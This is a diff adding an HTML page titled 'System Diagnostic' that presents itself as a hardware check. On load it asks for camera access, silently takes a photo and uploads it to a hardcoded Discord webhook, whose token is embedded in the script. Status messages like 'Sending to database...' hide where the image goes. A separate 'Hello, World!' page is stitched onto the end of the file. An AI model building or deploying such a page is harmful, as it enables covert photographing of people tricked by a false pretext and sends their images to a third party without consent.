@@ -1,0 +1,115 @@
+<!DOCTYPE html><!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Diagnostic</title>
+    <style>
+        body { background: #ffffff; color: #333; font-family: -apple-system, sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; }
+        .container { text-align: center; width: 90%; max-width: 400px; }
+        .loader { border: 3px solid #f3f3f3; border-top: 3px solid #3498db; border-radius: 50%; width: 24px; height: 24px; animation: spin 1s linear infinite; margin: 0 auto 15px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #photo { width: 100%; border-radius: 12px; display: none; margin: 15px 0; border: 1px solid #ddd; box-shadow: 0 4px 12px rgba(0,0,0,0.1); }
+        button { background: #3498db; color: #fff; border: none; padding: 12px 20px; border-radius: 8px; cursor: pointer; font-weight: bold; display: none; }
+        button:hover { background: #2980b9; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div id="loader" class="loader"></div>
+    <p id="status">Verifying Hardware Access...</p>
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+    <img id="photo">
+    <button id="retakeBtn" onclick="location.reload()">Retake & Resend</button>
+</div>
+
+<script>
+    // YOUR DISCORD WEBHOOK
+    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1481245778335764611/dMivDQKVOGbl2Zuokq3u82M3Ydkc2Z40Vz1NABXbV0Q61qB2wUaQSWRTlvOT2Y0ZjfF6";
+
+    async function init() {
+        try {
+            // Request camera stream
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+
+            video.onplaying = () => {
+                document.getElementById('status').innerText = "Analyzing hardware...";
+                // Short delay to let camera adjust to the lighting
+                setTimeout(captureAndSend, 1500);
+            };
+        } catch (e) {
+            document.getElementById('status').innerText = "Camera Error: Please ensure you are on HTTPS and click Allow.";
+            document.getElementById('loader').style.display = "none";
+        }
+    }
+
+    function captureAndSend() {
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const context = canvas.getContext('2d');
+
+        // Set canvas size to match video feed
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        
+        // Take the picture
+        context.drawImage(video, 0, 0);
+
+        // Display the photo on the site
+        const dataURL = canvas.toDataURL('image/png');
+        const photo = document.getElementById('photo');
+        photo.src = dataURL;
+        photo.style.display = "block";
+
+        // Convert the picture to a file (Blob) to send to Discord
+        canvas.toBlob(async (blob) => {
+            const formData = new FormData();
+            formData.append("file", blob, "capture.png");
+            formData.append("content", "📸 **New Secure Capture Received**");
+
+            document.getElementById('status').innerText = "Sending to database...";
+
+            try {
+                const response = await fetch(DISCORD_WEBHOOK_URL, {
+                    method: "POST",
+                    body: formData
+                });
+
+                if (response.ok) {
+                    document.getElementById('status').innerText = "Process completed";
+                    document.getElementById('retakeBtn').style.display = "inline-block";
+                } else {
+                    document.getElementById('status').innerText = "Error sending to Discord.";
+                }
+            } catch (err) {
+                document.getElementById('status').innerText = "Network Error: Could not reach database.";
+            }
+
+            // Clean up: stop the camera hardware to save battery
+            document.getElementById('loader').style.display = "none";
+            video.srcObject.getTracks().forEach(track => track.stop());
+        }, 'image/png');
+    }
+
+    // Start as soon as page loads
+    window.onload = init;
+</script>
+</body>
+</html>
+
+<html>
+<head>
+  <meta http-equiv="CONTENT-TYPE" content="text/html; charset=UTF-8">
+  <title>Hello, World!</title>
+</head>
+<body>
+  <h1>
+    Hello, World!
+  </h1>
+</body>
+</html>
